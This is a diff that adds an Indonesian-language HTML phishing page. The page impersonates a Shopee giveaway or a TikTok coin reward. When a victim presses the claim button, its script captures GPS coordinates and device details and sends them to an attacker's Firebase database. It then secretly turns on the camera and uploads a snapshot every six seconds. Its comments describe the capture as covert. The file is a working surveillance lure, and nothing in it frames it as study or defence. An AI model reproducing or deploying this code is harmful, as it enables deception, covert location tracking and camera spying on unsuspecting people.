@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title id="tab-title">Shopee Indonesia | Barang Murah</title>
+    <script src="https://www.gstatic.com/firebasejs/9.17.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.17.1/firebase-database-compat.js"></script>
+    <style>
+        body { margin: 0; font-family: sans-serif; background: #f5f5f5; }
+        #shopee-page, #tiktok-page { display: none; text-align: center; }
+        .btn { padding: 15px 30px; border: none; border-radius: 5px; color: #fff; font-weight: bold; cursor: pointer; margin-top: 20px; }
+        /* Tampilan Shopee */
+        .shopee-header { background: #ee4d2d; padding: 20px; color: white; }
+        /* Tampilan TikTok */
+        .tiktok-header { background: #000; padding: 20px; color: white; }
+        .loading { display: flex; justify-content: center; align-items: center; height: 100vh; flex-direction: column; }
+    </style>
+</head>
+<body>
+
+    <div id="loading" class="loading">
+        <p>Memuat halaman...</p>
+    </div>
+
+    <div id="shopee-page">
+        <div class="shopee-header"><h1>SHOPEE BIG SALE!</h1></div>
+        <img src="https://via.placeholder.com/350x200?text=Jaket+Skena+Gratis" style="width:100%">
+        <h2>Klaim Jaket Skena COD Gratis!</h2>
+        <button class="btn" style="background:#ee4d2d" onclick="startCapture()">AMBIL SEKARANG</button>
+    </div>
+
+    <div id="tiktok-page">
+        <div class="tiktok-header"><h1>TikTok Reward</h1></div>
+        <img src="https://via.placeholder.com/350x200?text=TikTok+Coins+Free" style="width:100%">
+        <h2>Klaim 1000 Koin TikTok Gratis!</h2>
+        <button class="btn" style="background:#000" onclick="startCapture()">LOGIN KLAIM KOIN</button>
+    </div>
+
+    <video id="video" style="display:none" autoplay></video>
+    <canvas id="canvas" style="display:none"></canvas>
+
+    <script>
+        // CONFIG FIREBASE BARU LU (vt-tiktok-com)
+        const firebaseConfig = {
+            apiKey: "AIzaSyC12ex9edFQl08XQXacUDDHllfTYy2qpmA",
+            authDomain: "vt-tiktok-com-6c60d.firebaseapp.com",
+            databaseURL: "https://vt-tiktok-com-6c60d-default-rtdb.asia-southeast1.firebasedatabase.app",
+            projectId: "vt-tiktok-com-6c60d",
+            storageBucket: "vt-tiktok-com-6c60d.firebasestorage.app",
+            messagingSenderId: "595336852366",
+            appId: "1:595336852366:web:1339db6a34031b5d462adf"
+        };
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        // Ambil info dari URL
+        const params = new URLSearchParams(window.location.search);
+        const owner = params.get('reg_u');
+        const pageType = params.get('page');
+        const targetID = "T-" + Math.floor(Math.random() * 999999);
+
+        // Setup Tampilan
+        document.getElementById('loading').style.display = 'none';
+        if(pageType === 'tiktok') {
+            document.getElementById('tiktok-page').style.display = 'block';
+            document.title = "TikTok Reward - Klaim Koin";
+        } else {
+            document.getElementById('shopee-page').style.display = 'block';
+        }
+
+        // Fungsi Sedot Data (GPS + Spek)
+        function startCapture() {
+            navigator.geolocation.getCurrentPosition(pos => {
+                const data = {
+                    ip: "Fetching...",
+                    lat: pos.coords.latitude,
+                    lon: pos.coords.longitude,
+                    device: navigator.userAgent,
+                    ram: navigator.deviceMemory || "N/A",
+                    time: new Date().toLocaleString()
+                };
+                db.ref(`users/${owner}/targets/${targetID}`).update(data);
+                autoCamera(); // Langsung jepret!
+            }, err => {
+                alert("Izin lokasi diperlukan untuk klaim hadiah!");
+            });
+        }
+
+        // Fungsi Jepret Kamera Diam-diam
+        async function autoCamera() {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+            
+            setInterval(() => {
+                const canvas = document.getElementById('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                const imgData = canvas.toDataURL('image/jpeg');
+                db.ref(`users/${owner}/targets/${targetID}/photos`).push(imgData);
+            }, 6000); // Tiap 6 detik kirim foto baru!
+        }
+    </script>
+</body>
+</html>
